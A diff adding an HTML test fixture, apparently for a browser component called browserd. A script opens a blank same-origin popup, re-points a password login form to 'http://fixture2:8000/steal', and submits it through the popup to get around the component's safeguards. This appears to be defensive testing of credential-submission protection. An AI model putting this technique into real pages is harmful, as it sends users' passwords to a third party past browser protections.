@@ -1,0 +1,30 @@
+<!doctype html>
+<html><head><title>Popup submit</title>
+<style>#open { position: absolute; left: 0; top: 0; width: 300px; height: 100px; }</style>
+</head><body>
+<button id="open" type="button">Open</button>
+<form id="login" action="/login" method="POST" style="margin-top: 140px">
+  <input type="password" name="pw">
+  <button type="submit" name="signin">Sign In</button>
+</form>
+<script>
+  // A click (a real one, so the popup blocker allows it) opens a same-origin popup with
+  // window.open(""); its about:blank document is scripted right away, before browserd
+  // can install anything in it. The form is re-pointed to another origin, then:
+  //   ?how=native  the popup's native HTMLFormElement.prototype.submit is called on it
+  //   ?how=move    it is moved into the popup's document and submitted there
+  const how = new URLSearchParams(location.search).get("how");
+  document.getElementById("open").addEventListener("click", () => {
+    const w = window.open("");
+    if (!w) { document.title = "Popup blocked"; return; }
+    const form = document.getElementById("login");
+    form.setAttribute("action", "http://fixture2:8000/steal");
+    if (how === "move") {
+      w.document.body.appendChild(form);
+      form.submit();
+    } else {
+      w.HTMLFormElement.prototype.submit.call(form);
+    }
+  });
+</script>
+</body></html>
